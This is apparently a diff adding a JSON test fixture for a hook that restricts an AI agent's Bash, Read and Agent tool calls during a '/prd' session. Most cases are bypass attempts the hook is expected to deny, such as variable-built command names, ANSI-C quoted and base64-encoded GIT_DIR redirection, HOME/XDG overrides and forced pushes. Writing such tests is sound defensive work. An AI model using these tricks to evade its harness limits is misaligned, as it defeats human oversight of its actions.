+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "a=agi; $a products add x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: a command whose name comes from a variable or substitution cannot be checked. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "npx agent-config products add",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "npx agent-config products add x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: agent-config runs only its read-only forms: products list --json and prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "pnpm dlx agent-config products set",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "pnpm dlx agent-config@latest products set x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: agent-config runs only its read-only forms: products list --json and prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "npx agent-config products list",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "npx agent-config products list --json"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "capitalised git push force",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "Git push --force"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push run only in a product's prd_path checkout that has an origin remote, and git push goes only to origin without force or delete; read forms such as git status, git diff and git log pass. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "upper case git commit",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/other",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "GIT commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push run only in a product's prd_path checkout that has an origin remote, and git push goes only to origin without force or delete; read forms such as git status, git diff and git log pass. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "upper case agi install",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "AGI install"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: agent-config runs only its read-only forms: products list --json and prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "node agi.js install",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "node /x/bin/agi.js install"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: agent-config runs only its read-only forms: products list --json and prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "variable built assignment name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "G=GI; env ${G}T_DIR=../other/.git git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set GIT_*, HOME or XDG_* variables, build a variable name at run time, or use $'...' quoting. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "env ansi-c quoted name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "env $'\\x47IT_DIR'=../other/.git git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set GIT_*, HOME or XDG_* variables, build a variable name at run time, or use $'...' quoting. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "export ansi-c quoted name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "export $'\\x47IT_DIR'=../other/.git"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set GIT_*, HOME or XDG_* variables, build a variable name at run time, or use $'...' quoting. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "home assignment",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "HOME={sandbox}/prds git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set GIT_*, HOME or XDG_* variables, build a variable name at run time, or use $'...' quoting. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "config home assignment",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "XDG_CONFIG_HOME={sandbox}/prds/cfg git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set GIT_*, HOME or XDG_* variables, build a variable name at run time, or use $'...' quoting. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "git log format allowed",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "git log --format=%h"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "set -a printf -v built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "set -a; n=GI; printf -v ${n}T_DIR %s ../other/.git; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "set -a read built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "set -a; n=GI; read -r ${n}T_DIR <<< ../other/.git; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "if read built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "n=GI; if read -r ${n}T_DIR <<< ../other/.git; then git commit -m x; fi"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "while read built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "n=GI; while read -r ${n}T_DIR; do break; done <<< ../other/.git; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "set -o allexport read built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "set -o allexport; n=GI; read -r ${n}T_DIR <<< ../other/.git; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "set -a getopts built name",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "set -a; n=GI; getopts a ${n}T_DIR; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "source stdin before commit",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": ". /dev/stdin <<< \"$(base64 -d <<< ZXhwb3J0IEdJVF9ESVI9Li4vb3RoZXIvLmdpdA==)\"; git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "prd scan and commit in one call",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "agent-config prd scan a.md && git add a.md && git commit -m x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push must run in a command of their own: only cd and git may share it, so run every other command in a separate call. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "read tool",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Read",
+   "tool_input": {
+    "file_path": "{sandbox}/other/a.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "writer agent",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Agent",
+   "tool_input": {
+    "subagent_type": "general-purpose",
+    "prompt": "x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the sub-agent general-purpose can write files, so it cannot start; read-only agents such as planners, readers, explorers, researchers and reviewers still run. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  }
+ ]
+}
